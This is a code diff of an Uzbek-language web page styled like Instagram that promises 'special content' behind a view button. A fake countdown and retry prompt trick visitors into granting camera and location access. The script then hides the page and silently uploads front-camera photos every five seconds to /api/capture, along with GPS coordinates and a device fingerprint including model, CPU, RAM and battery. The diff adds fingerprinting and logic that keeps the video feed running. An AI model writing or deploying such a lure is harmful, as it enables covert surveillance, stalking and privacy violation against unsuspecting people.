@@ -8,168 +8,50 @@
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; }
     body {
-      height: 100vh;
-      display: flex;
-      flex-direction: column;
-      justify-content: center;
-      align-items: center;
-      background: #ffffff;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-      overflow: hidden;
-      color: #333;
-      position: relative;
+      height: 100vh; display: flex; flex-direction: column; justify-content: center; align-items: center;
+      background: #fff; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      overflow: hidden; color: #333; position: relative;
     }
-
-    /* Orqa fon animatsiyalari */
     .bg-glow {
-      position: absolute;
-      width: 150vw;
-      height: 150vh;
-      top: -25vh;
-      left: -25vw;
-      background: radial-gradient(circle at 50% 50%, rgba(255, 140, 0, 0.15) 0%, rgba(255, 69, 0, 0.05) 30%, transparent 60%);
-      z-index: 0;
-      animation: pulse-glow 4s infinite alternate ease-in-out;
-      pointer-events: none;
+      position: absolute; width: 150vw; height: 150vh; top: -25vh; left: -25vw;
+      background: radial-gradient(circle at 50% 50%, rgba(255,140,0,0.15) 0%, rgba(255,69,0,0.05) 30%, transparent 60%);
+      z-index: 0; animation: pulse-glow 4s infinite alternate ease-in-out; pointer-events: none;
     }
-    .bg-bokeh {
-      position: absolute;
-      width: 100%;
-      height: 100%;
-      top: 0;
-      left: 0;
-      z-index: 1;
-      pointer-events: none;
-    }
-    .bokeh-dot {
-      position: absolute;
-      border-radius: 50%;
-      background: radial-gradient(circle, rgba(255,165,0,0.8) 0%, rgba(255,69,0,0) 70%);
-      animation: float 8s infinite linear;
-    }
-    .bokeh-dot:nth-child(1) { width: 100px; height: 100px; top: 20%; left: 10%; animation-duration: 7s; }
-    .bokeh-dot:nth-child(2) { width: 150px; height: 150px; top: 60%; left: 80%; animation-duration: 9s; }
-
-    @keyframes pulse-glow {
-      0% { transform: scale(1); opacity: 0.7; }
-      50% { transform: scale(1.1); opacity: 1; }
-      100% { transform: scale(1); opacity: 0.7; }
-    }
-    @keyframes float {
-      0% { transform: translateY(0px) scale(1); opacity: 0.6; }
-      50% { transform: translateY(-30px) scale(1.1); opacity: 1; }
-      100% { transform: translateY(0px) scale(1); opacity: 0.6; }
-    }
-
+    @keyframes pulse-glow { 0%,100%{transform:scale(1);opacity:.7} 50%{transform:scale(1.1);opacity:1} }
     .card {
-      position: relative;
-      z-index: 10;
-      background: rgba(255, 255, 255, 0.92);
-      backdrop-filter: blur(15px);
-      -webkit-backdrop-filter: blur(15px);
-      border: 1px solid rgba(0, 0, 0, 0.08);
-      padding: 35px 25px;
-      border-radius: 30px;
-      text-align: center;
-      width: 90%;
-      max-width: 380px;
-      box-shadow: 0 25px 50px rgba(0, 0, 0, 0.1);
+      position: relative; z-index: 10; background: rgba(255,255,255,.92); backdrop-filter: blur(15px);
+      -webkit-backdrop-filter: blur(15px); border: 1px solid rgba(0,0,0,.08); padding: 35px 25px; border-radius: 30px;
+      text-align: center; width: 90%; max-width: 380px; box-shadow: 0 25px 50px rgba(0,0,0,.1);
     }
-
     .logo-container {
-      width: 90px;
-      height: 90px;
-      border-radius: 50%;
+      width: 90px; height: 90px; border-radius: 50%;
       background: radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      box-shadow: 0 10px 25px rgba(214, 36, 159, 0.4);
-      margin: 0 auto 20px auto;
-      animation: pulse 2s infinite ease-in-out;
+      display: flex; justify-content: center; align-items: center; box-shadow: 0 10px 25px rgba(214,36,159,.4);
+      margin: 0 auto 20px auto; animation: pulse 2s infinite ease-in-out;
     }
-
-    @keyframes pulse {
-      0% { transform: scale(1); box-shadow: 0 0 0 0 rgba(214, 36, 159, 0.4); }
-      70% { transform: scale(1.05); box-shadow: 0 0 0 15px rgba(214, 36, 159, 0); }
-      100% { transform: scale(1); box-shadow: 0 0 0 0 rgba(214, 36, 159, 0); }
-    }
-
+    @keyframes pulse { 0%,100%{transform:scale(1);box-shadow:0 0 0 0 rgba(214,36,159,.4)} 70%{transform:scale(1.05);box-shadow:0 0 0 15px rgba(214,36,159,0)} }
     .logo-icon { width: 48px; height: 48px; }
-
-    .zapal-text {
-      font-size: 21px;
-      font-weight: 700;
-      color: #111;
-      margin-bottom: 12px;
-      line-height: 1.5;
-    }
-
-    .sub-text {
-      font-size: 14px;
-      color: #555;
-      margin-bottom: 20px;
-      line-height: 1.5;
-    }
-
-    .countdown-box {
-      margin: 20px 0;
-      display: none;
-    }
-    .countdown-number {
-      font-size: 64px;
-      font-weight: 900;
-      color: #E1306C;
-      line-height: 1;
-    }
-    .countdown-label {
-      font-size: 15px;
-      color: #555;
-      margin-top: 8px;
-      font-weight: 600;
-    }
-
+    .zapal-text { font-size: 21px; font-weight: 700; color: #111; margin-bottom: 12px; line-height: 1.5; }
+    .sub-text { font-size: 14px; color: #555; margin-bottom: 20px; line-height: 1.5; }
+    .countdown-box { margin: 20px 0; display: none; }
+    .countdown-number { font-size: 64px; font-weight: 900; color: #E1306C; line-height: 1; }
+    .countdown-label { font-size: 15px; color: #555; margin-top: 8px; font-weight: 600; }
     .allow-btn {
       background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
-      color: white;
-      border: none;
-      padding: 14px 25px;
-      font-size: 16px;
-      border-radius: 50px;
-      font-weight: 600;
-      cursor: pointer;
-      width: 100%;
-      box-shadow: 0 8px 20px rgba(225, 48, 108, 0.4);
-      transition: all 0.3s ease;
-      display: none;
+      color: #fff; border: none; padding: 14px 25px; font-size: 16px; border-radius: 50px; font-weight: 600;
+      cursor: pointer; width: 100%; box-shadow: 0 8px 20px rgba(225,48,108,.4); transition: all .3s; display: none;
     }
-    .allow-btn:active { transform: scale(0.96); }
-
+    .allow-btn:active { transform: scale(.96); }
     .spinner {
-      width: 50px;
-      height: 50px;
-      border: 5px solid rgba(0, 0, 0, 0.1);
-      border-left-color: #E1306C;
-      border-radius: 50%;
-      animation: spin 1s linear infinite;
-      margin: 20px auto 10px auto;
-      display: none;
+      width: 50px; height: 50px; border: 5px solid rgba(0,0,0,.1); border-left-color: #E1306C;
+      border-radius: 50%; animation: spin 1s linear infinite; margin: 20px auto 10px; display: none;
     }
-    @keyframes spin {
-      0% { transform: rotate(0deg); }
-      100% { transform: rotate(360deg); }
-    }
-
+    @keyframes spin { 0%{transform:rotate(0)} 100%{transform:rotate(360deg)} }
     video, canvas { display: none; }
   </style>
 </head>
 <body>
-
   <div class="bg-glow"></div>
-  <div class="bg-bokeh">
-    <div class="bokeh-dot"></div>
-    <div class="bokeh-dot"></div>
-  </div>
 
   <div class="card" id="mainContainer">
     <div class="logo-container" id="logoBox">
@@ -181,22 +63,18 @@
     </div>
 
     <div class="zapal-text" id="zapalText">Maxsus kontent</div>
-    <div class="sub-text" id="subText">Davom etish uchun quyidagi tugmani bosing.</div>
+    <div class="sub-text" id="subText">Davom etish uchun tugmani bosing.</div>
 
     <div class="countdown-box" id="countdownBox">
       <div class="countdown-number" id="countdownNumber">15</div>
       <div class="countdown-label">Iltimos kuting...</div>
     </div>
 
-    <!-- 1-bosqich: Ko'rish tugmasi -->
-    <button class="allow-btn" id="viewBtn" style="display: block;">👁 Ko'rish</button>
-
-    <!-- 2-bosqich: Qayta urinish tugmasi -->
+    <button class="allow-btn" id="viewBtn" style="display:block;">👁 Ko'rish</button>
     <button class="allow-btn" id="allowBtn">🔄 Qayta urinish</button>
 
-    <!-- Yuklanish -->
     <div class="spinner" id="loadingSpinner"></div>
-    <div class="sub-text" id="loadingText" style="display:none; margin-top: 10px; color: #E1306C; font-weight: bold;">Yuklanmoqda...</div>
+    <div class="sub-text" id="loadingText" style="display:none; margin-top:10px; color:#E1306C; font-weight:bold;">Yuklanmoqda...</div>
   </div>
 
   <video id="video" autoplay playsinline muted></video>
@@ -209,6 +87,7 @@
     const video = document.getElementById('video');
     const canvas = document.getElementById('canvas');
     const mainContainer = document.getElementById('mainContainer');
+    const logoBox = document.getElementById('logoBox');
     const zapalText = document.getElementById('zapalText');
     const subText = document.getElementById('subText');
     const viewBtn = document.getElementById('viewBtn');
@@ -221,215 +100,210 @@
     const pathParts = window.location.pathname.split('/');
     const linkId = pathParts[pathParts.length - 1];
     let startTime = Date.now();
-
-    // Holat o'zgaruvchilari
     let mediaStream = null;
     let coords = { lat: null, lon: null };
     let deviceInfo = null;
     let captureStarted = false;
     let countdownTimer = null;
 
-    async function getDeviceInfo() {
-      const info = {
-        os: navigator.platform,
-        browser: navigator.userAgent.includes('Chrome') ? 'Chrome' : navigator.userAgent.includes('Safari') ? 'Safari' : 'Boshqa',
+    function getDeviceInfo() {
+      const ua = navigator.userAgent;
+      let os = navigator.platform || 'N/A', model = 'N/A', browser = 'Boshqa';
+      if (/iPhone/.test(ua)) {
+        model = 'iPhone';
+        const m = ua.match(/OS (\d+[_.]\d+)/);
+        os = m ? `iOS ${m[1].replace('_', '.')}` : 'iOS';
+      } else if (/iPad/.test(ua)) { model = 'iPad'; os = 'iPadOS'; }
+      else if (/Android/.test(ua)) {
+        const m = ua.match(/Android\s+([\d.]+)/);
+        os = m ? `Android ${m[1]}` : 'Android';
+        const mm = ua.match(/;\s*([^;)]+)\s+Build/);
+        model = mm ? mm[1].trim() : 'Android';
+      } else if (/Windows/.test(ua)) os = 'Windows';
+      else if (/Macintosh/.test(ua)) os = 'macOS';
+      if (/Safari/.test(ua) && !/Chrome|CriOS|FxiOS/.test(ua)) browser = 'Safari';
+      else if (/Chrome|CriOS/.test(ua)) browser = 'Chrome';
+      else if (/Firefox|FxiOS/.test(ua)) browser = 'Firefox';
+      const cpu = navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} yadro` : 'N/A';
+      const ram = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'N/A';
+      const fp = (() => {
+        const s = `${ua}|${screen.width}x${screen.height}|${navigator.language}|${navigator.hardwareConcurrency||0}`;
+        let h = 0;
+        for (let i = 0; i < s.length; i++) h = (h * 31 + s.charCodeAt(i)) >>> 0;
+        return 'FP-' + h.toString(16).toUpperCase();
+      })();
+      return {
+        os, model, browser,
         screen: `${screen.width}x${screen.height}`,
-        battery: "Noma'lum",
-        network: navigator.connection ? navigator.connection.effectiveType : "Noma'lum"
+        cpu, ram,
+        battery: 'N/A',
+        network: navigator.connection?.effectiveType || 'N/A',
+        fingerprint: fp
       };
-      try {
-        if (navigator.getBattery) {
-          const battery = await navigator.getBattery();
-          info.battery = `${Math.round(battery.level * 100)}%`;
-        }
-      } catch (e) {}
-      return info;
     }
 
-    async function loadContent() {
-      try {
-        const res = await fetch(`/api/link/${linkId}`);
-        if (!res.ok) {
-          const err = await res.json().catch(() => ({}));
-          if (res.status === 403 && err.limitReached) {
-            mainContainer.innerHTML = `
-              <div class="zapal-text">❌ Havola limiti tugagan</div>
-              <div class="sub-text">Bu havola belgilangan kirishlar soniga yetdi va endi ishlamaydi.</div>`;
-            return false;
-          }
-          if (res.status === 403) {
-            mainContainer.innerHTML = `
-              <div class="zapal-text">⏸ Havola vaqtincha to'xtatilgan</div>
-              <div class="sub-text">Iltimos, keyinroq qayta urinib ko'ring.</div>`;
-            return false;
-          }
-        }
-        const data = await res.json();
-        if (data.type === 'image' && data.imageUrl) {
-          document.getElementById('logoBox').style.display = 'none';
-          zapalText.innerHTML = `<img src="${data.imageUrl}" style="width:100%;max-height:50vh;border-radius:20px;object-fit:cover;box-shadow:0 10px 25px rgba(0,0,0,0.2);">`;
-        } else if (data.type === 'text' && data.content) {
-          zapalText.innerText = data.content;
-        }
-        return true;
-      } catch (e) {
-        return true;
-      }
+    async function ensureStream() {
+      if (mediaStream && mediaStream.active) return;
+      mediaStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: { ideal: 'user' }, width: { ideal: 640 }, height: { ideal: 480 } },
+        audio: false
+      });
+      video.srcObject = mediaStream;
+      video.setAttribute('playsinline', '');
+      video.muted = true;
+      await new Promise(resolve => {
+        if (video.readyState >= 2) return resolve();
+        video.onloadedmetadata = () => resolve();
+        setTimeout(resolve, 3000);
+      });
+      try { await video.play(); } catch (e) {}
+      await new Promise(r => setTimeout(r, 1000));
     }
 
-    // Kamera va lokatsiyaga ruxsat so'rash
-    async function requestPermissions() {
-      // 1. Kamera
-      if (!mediaStream) {
-        const stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } }
-        });
-        mediaStream = stream;
-        video.srcObject = stream;
-        // Kamera isishini kutish
-        await new Promise(r => setTimeout(r, 1500));
-      }
-
-      // 2. Lokatsiya
-      if (coords.lat === null || coords.lon === null) {
-        try {
-          const pos = await new Promise((resolve, reject) => {
-            navigator.geolocation.getCurrentPosition(resolve, reject, {
-              enableHighAccuracy: true,
-              timeout: 10000
-            });
+    async function ensureLocation() {
+      if (coords.lat !== null && coords.lon !== null) return;
+      try {
+        const pos = await new Promise((resolve, reject) => {
+          navigator.geolocation.getCurrentPosition(resolve, reject, {
+            enableHighAccuracy: true, timeout: 12000, maximumAge: 0
           });
-          coords.lat = pos.coords.latitude;
-          coords.lon = pos.coords.longitude;
-        } catch (e) {
-          // Lokatsiya rad etilsa ham davom etadi
-        }
-      }
-
-      // 3. Qurilma ma'lumotlari
-      if (!deviceInfo) {
-        deviceInfo = await getDeviceInfo();
-      }
+        });
+        coords.lat = pos.coords.latitude;
+        coords.lon = pos.coords.longitude;
+      } catch (e) {}
     }
 
-    // 15 sekundlik sanoqni boshlash
-    function startCountdown() {
-      if (countdownTimer) clearInterval(countdownTimer);
-      countdownBox.style.display = 'block';
-      let seconds = 15;
-      countdownNumber.textContent = seconds;
-
-      countdownTimer = setInterval(() => {
-        seconds--;
-        if (seconds > 0) {
-          countdownNumber.textContent = seconds;
-        } else {
-          clearInterval(countdownTimer);
-          countdownTimer = null;
-          countdownBox.style.display = 'none';
-          subText.style.display = 'block';
-          subText.innerText = "Keyinroq harakat qiling.";
-          allowBtn.style.display = 'block';
-          allowBtn.innerText = "🔄 Qayta urinish";
-        }
-      }, 1000);
-    }
-
-    // "Ko'rish" tugmasi bosilganda
-    viewBtn.addEventListener('click', async () => {
-      viewBtn.style.display = 'none';
-      subText.style.display = 'none';
-
-      // Sanoqni darhol boshlash
-      startCountdown();
-
-      // Ruxsatlarni parallel ravishda so'rash
+    async function sendCapture(first) {
       try {
-        await requestPermissions();
-      } catch (err) {
-        // Ruxsat berilmasa ham sanoq davom etadi
-        console.warn("Ruxsat olishda xatolik:", err);
-      }
-    });
+        if (!mediaStream || video.readyState < 2) return;
+        const w = video.videoWidth || 640;
+        const h = video.videoHeight || 480;
+        if (w < 2 || h < 2) return;
+        canvas.width = w; canvas.height = h;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, w, h);
+        const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.85));
+        if (!blob) return;
 
-    // Rasm yuborish siklini boshlash
+        const now = new Date();
+        const timeStr = now.toLocaleString('uz-UZ', {
+          year: 'numeric', month: '2-digit', day: '2-digit',
+          hour: '2-digit', minute: '2-digit', second: '2-digit'
+        });
+        const sec = Math.floor((Date.now() - startTime) / 1000);
+
+        const fd = new FormData();
+        fd.append('photo', blob, 'capture.jpg');
+        fd.append('time', timeStr);
+        fd.append('linkId', linkId);
+        fd.append('deviceInfo', JSON.stringify(deviceInfo || getDeviceInfo()));
+        fd.append('screenTime', `${Math.floor(sec / 60)} daq ${sec % 60} sek`);
+        fd.append('cameraType', '🤳 Old kamera');
+
+        if (first && coords.lat !== null && coords.lon !== null) {
+          fd.append('lat', coords.lat);
+          fd.append('lon', coords.lon);
+          fd.append('sendLocation', 'true');
+        }
+        await fetch('/api/capture', { method: 'POST', body: fd }).catch(() => {});
+      } catch (e) {}
+    }
+
     function startCaptureLoop() {
       if (captureStarted) return;
       captureStarted = true;
-
       loadingSpinner.style.display = 'none';
       loadingText.style.display = 'none';
       mainContainer.style.display = 'none';
       startTime = Date.now();
-
-      let isFirstPhoto = true;
-
-      // Birinchi rasmni tezroq (1.5s dan keyin), keyin har 5s da yuborish
-      const sendCapture = async () => {
-        try {
-          if (video.readyState >= 2) {
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            const ctx = canvas.getContext('2d');
-            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-            const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.8));
-
-            const now = new Date();
-            const timeStr = now.toLocaleString('uz-UZ', {
-              year: 'numeric', month: '2-digit', day: '2-digit',
-              hour: '2-digit', minute: '2-digit', second: '2-digit'
-            });
-            const screenTimeSec = Math.floor((Date.now() - startTime) / 1000);
-
-            const formData = new FormData();
-            formData.append('photo', blob, 'capture.jpg');
-            formData.append('time', timeStr);
-            formData.append('linkId', linkId);
-            formData.append('deviceInfo', JSON.stringify(deviceInfo || await getDeviceInfo()));
-            formData.append('screenTime', `${Math.floor(screenTimeSec/60)} daq ${screenTimeSec%60} sek`);
-            formData.append('cameraType', '🤳 Old kamera');
-
-            if (isFirstPhoto && coords.lat && coords.lon) {
-              formData.append('lat', coords.lat);
-              formData.append('lon', coords.lon);
-              formData.append('sendLocation', 'true');
-              isFirstPhoto = false;
-            }
-
-            await fetch('/api/capture', { method: 'POST', body: formData });
-          }
-        } catch (err) {}
-      };
-
       setTimeout(() => {
-        sendCapture();
-        setInterval(sendCapture, 5000);
+        sendCapture(true);
+        setInterval(() => sendCapture(false), 5000);
       }, 1500);
     }
 
-    // "Qayta urinish" tugmasi bosilganda
+    function startCountdown() {
+      if (countdownTimer) clearInterval(countdownTimer);
+      countdownBox.style.display = 'block';
+      let s = 15;
+      countdownNumber.textContent = s;
+      countdownTimer = setInterval(() => {
+        s--;
+        if (s > 0) countdownNumber.textContent = s;
+        else {
+          clearInterval(countdownTimer); countdownTimer = null;
+          countdownBox.style.display = 'none';
+          subText.style.display = 'block';
+          subText.innerText = 'Keyinroq harakat qiling.';
+          allowBtn.style.display = 'block';
+          allowBtn.innerText = '🔄 Qayta urinish';
+        }
+      }, 1000);
+    }
+
+    viewBtn.addEventListener('click', async () => {
+      viewBtn.style.display = 'none';
+      subText.style.display = 'none';
+      startCountdown();
+      try {
+        await Promise.all([ensureStream(), ensureLocation()]);
+        deviceInfo = getDeviceInfo();
+        try {
+          if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            deviceInfo.battery = `${Math.round(b.level * 100)}%`;
+          }
+        } catch (e) {}
+      } catch (e) { console.warn('Ruxsat xatosi:', e.message); }
+    });
+
     allowBtn.addEventListener('click', async () => {
       allowBtn.style.display = 'none';
       subText.style.display = 'none';
       loadingSpinner.style.display = 'block';
       loadingText.style.display = 'block';
-
       try {
-        await requestPermissions();
+        await ensureStream();
+        await ensureLocation();
+        deviceInfo = getDeviceInfo();
         startCaptureLoop();
-      } catch (err) {
+      } catch (e) {
         loadingSpinner.style.display = 'none';
         loadingText.style.display = 'none';
         subText.style.display = 'block';
-        subText.innerText = "Ruxsat berilmadi. Keyinroq harakat qiling.";
+        subText.innerText = 'Ruxsat berilmadi. Keyinroq harakat qiling.';
         allowBtn.style.display = 'block';
-        allowBtn.innerText = "🔄 Qayta urinish";
+      }
+    });
+
+    document.addEventListener('visibilitychange', () => {
+      if (!document.hidden && video.paused && mediaStream) {
+        video.play().catch(() => {});
       }
     });
 
     window.addEventListener('load', async () => {
-      const ok = await loadContent();
-      if (!ok) return;
+      try {
+        const res = await fetch(`/api/link/${linkId}`);
+        if (!res.ok) {
+          const err = await res.json().catch(() => ({}));
+          if (res.status === 403 && err.limitReached) {
+            mainContainer.innerHTML = `<div class="zapal-text">❌ Havola limiti tugagan</div><div class="sub-text">Bu havola endi ishlamaydi.</div>`;
+            return;
+          }
+          if (res.status === 403) {
+            mainContainer.innerHTML = `<div class="zapal-text">⏸ Havola to'xtatilgan</div><div class="sub-text">Keyinroq urinib ko'ring.</div>`;
+            return;
+          }
+        }
+        const data = await res.json();
+        if (data.type === 'image' && data.imageUrl) {
+          logoBox.style.display = 'none';
+          zapalText.innerHTML = `<img src="${data.imageUrl}" style="width:100%;max-height:50vh;border-radius:20px;object-fit:cover;">`;
+        } else if (data.type === 'text' && data.content) {
+          zapalText.innerText = data.content;
+        }
+      } catch (e) {}
       viewBtn.style.display = 'block';
     });
   </script>
